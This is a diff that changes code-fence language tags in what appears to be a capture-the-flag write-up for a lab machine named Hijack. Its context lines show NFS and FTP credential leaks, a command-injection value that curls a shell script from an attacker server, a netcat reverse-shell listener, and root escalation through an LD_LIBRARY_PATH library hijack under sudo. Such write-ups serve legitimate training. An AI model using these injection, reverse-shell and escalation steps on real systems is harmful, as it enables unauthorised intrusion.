@@ -31,7 +31,7 @@ nmap -sVC -p21,22,80,111,2049,43595,46241,49570,57793 $TARGET -oN service
 ```
 
 **Output**
-```
+```text
 PORT      STATE SERVICE  VERSION
 21/tcp    open  ftp      vsftpd 3.0.3
 22/tcp    open  ssh      OpenSSH 7.2p2 Ubuntu 4ubuntu2.10 (Ubuntu Linux; protocol 2.0)
@@ -65,7 +65,7 @@ showmount -e $TARGET
 ```
 
 **Output:**
-```
+```text
 Export list for 10.130.140.158:
 /mnt/share *
 ```
@@ -81,7 +81,7 @@ sudo ls -la /tmp/nfs_mount
 
 Inspecting the permissions of the mounted directory:
 
-```
+```text
 drwx------  2 1003 1003 4.0K Aug  8  2023 nfs_mount
 ```
 
@@ -97,7 +97,7 @@ cat for_employees.txt
 ```
 
 **Output:**
-```
+```text
 ftp creds :
 
 ftpuser:W3stV1rg1n14M0un741nM4m4
@@ -116,7 +116,7 @@ get *
 ```
 
 **Output:**
-```
+```text
 .  ..  .from_admin.txt  .passwords_list.txt  service  silent  test.txt
 ```
 
@@ -124,7 +124,7 @@ get *
 cat .from_admin.txt
 ```
 
-```
+```text
 To all employees, this is "admin" speaking,
 i came up with a safe list of passwords that you all can use on the site, these passwords
 don't appear on any wordlist i tested so far, so i encourage you to use them, even me i'm
@@ -176,7 +176,7 @@ done < "$PASSFILE"
 ```
 
 **Output:**
-```
+```text
 [+] Password found: <password>
 [+] Cookie: PHPSESSID=<cookie>
 ```
@@ -197,7 +197,7 @@ python3 -m http.server 8080
 
 From the service field we download the shell to `/tmp`:
 
-```
+```text
 ssh&&curl http://192.168.160.214:8080/shell.sh -o /tmp/shell.sh
 ```
 
@@ -209,7 +209,7 @@ nc -lvnp 4242
 
 In the service field:
 
-```
+```text
 &&bash /tmp/shell.sh
 ```
 
@@ -237,7 +237,7 @@ cat /var/www/html/config.php
 ```
 
 **Output:**
-```
+```php
 $servername = "localhost";
 $username = "rick";
 $password = "N3v3rG0nn4G1v3Y0uUp";
@@ -255,7 +255,7 @@ sudo -l
 ```
 
 **Output:**
-```
+```text
 User rick may run the following commands on Hijack:
     (root) /usr/sbin/apache2 -f /etc/apache2/apache2.conf -d /etc/apache2
     env_keep+=LD_LIBRARY_PATH
@@ -272,7 +272,7 @@ ldd /usr/sbin/apache2
 ```
 
 **Output:**
-```
+```text
 libcrypt.so.1 => /lib/x86_64-linux-gnu/libcrypt.so.1
 ```
 
@@ -300,7 +300,7 @@ sudo LD_LIBRARY_PATH=/tmp /usr/sbin/apache2 -f /etc/apache2/apache2.conf -d /etc
 ```
 
 **Output:**
-```
+```bash
 root@Hijack:~# whoami
 root
 cat /root/root.txt
